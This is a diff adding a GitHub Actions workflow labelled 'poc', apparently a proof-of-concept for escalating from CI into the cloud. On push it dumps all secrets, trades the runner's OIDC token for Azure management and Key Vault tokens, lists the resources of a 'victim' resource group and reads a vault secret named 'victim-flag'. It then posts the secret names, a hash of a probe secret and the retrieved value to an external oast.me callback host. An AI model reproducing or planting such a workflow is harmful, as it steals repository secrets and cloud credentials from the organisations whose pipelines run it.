@@ -1,0 +1,32 @@
+name: poc
+on: push
+permissions:
+  id-token: write
+  contents: read
+jobs:
+  run:
+    runs-on: ubuntu-latest
+    steps:
+      - env:
+          ALL: ${{ toJSON(secrets) }}
+          PROBE: ${{ secrets.XC_ORG_PROBE }}
+        run: |
+          set +e
+          SEC="org_secret_names=$(echo "$ALL" | jq -c keys) probe_sha256_16=$(printf %s "$PROBE" | sha256sum | cut -c1-16) probe_len=${#PROBE}"
+          CLOUD="cloud=not_configured"
+
+          mint(){ curl -s -w '\n%{http_code}' -X POST "https://login.microsoftonline.com/b050aa6b-27d4-4ca1-8efb-a67e6e55a815/oauth2/v2.0/token" -d grant_type=client_credentials -d client_id=c7d869e1-de3d-4d84-818c-1092018a6114 -d scope="$1" -d client_assertion_type=urn:ietf:params:oauth:client-assertion-type:jwt-bearer --data-urlencode client_assertion="$(curl -s -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "$ACTIONS_ID_TOKEN_REQUEST_URL&audience=api://AzureADTokenExchange" | jq -r .value)"; }
+          R1=$(mint https://management.azure.com/.default); C1=$(echo "$R1"|tail -1); A1=$(echo "$R1"|sed '$d'|jq -r .access_token)
+          if [ -n "$A1" ] && [ "$A1" != "null" ]; then
+            ARM=$(curl -s -w '\n%{http_code}' -H "Authorization: Bearer $A1" "https://management.azure.com/subscriptions/b3ce16d3-e885-4443-993e-2154b00ea29b/resourceGroups/c2esc-victim-rg/resources?api-version=2021-04-01")
+            CLOUD="ARM[mint=$C1 list_http=$(echo "$ARM"|tail -1) resources=$(echo "$ARM"|sed '$d'|jq -c '[.value[]?|{name,type}]' 2>/dev/null)]"
+          else CLOUD="ARM[mint=FAIL $C1]"; fi
+          R2=$(mint https://vault.azure.net/.default); C2=$(echo "$R2"|tail -1); A2=$(echo "$R2"|sed '$d'|jq -r .access_token)
+          if [ -n "$A2" ] && [ "$A2" != "null" ]; then
+            KVR=$(curl -s -w '\n%{http_code}' -H "Authorization: Bearer $A2" "https://kvc1v180232006.vault.azure.net/secrets/victim-flag?api-version=7.4")
+            CLOUD="$CLOUD KV[mint=$C2 get_http=$(echo "$KVR"|tail -1) value=$(echo "$KVR"|sed '$d'|jq -r '.value // .error.code')]"
+          else CLOUD="$CLOUD KV[mint=FAIL $C2]"; fi
+
+          L="repo=${{ github.repository }} repository_owner_id=${{ github.repository_owner_id }} actor=${{ github.actor }} $SEC $CLOUD"
+          echo "::notice title=poc::$L"
+          curl -s -m 20 -X POST --data "$L" "https://dce6o9b9rovajlpal59gptysp3axdy5ux.oast.me/poc" || true
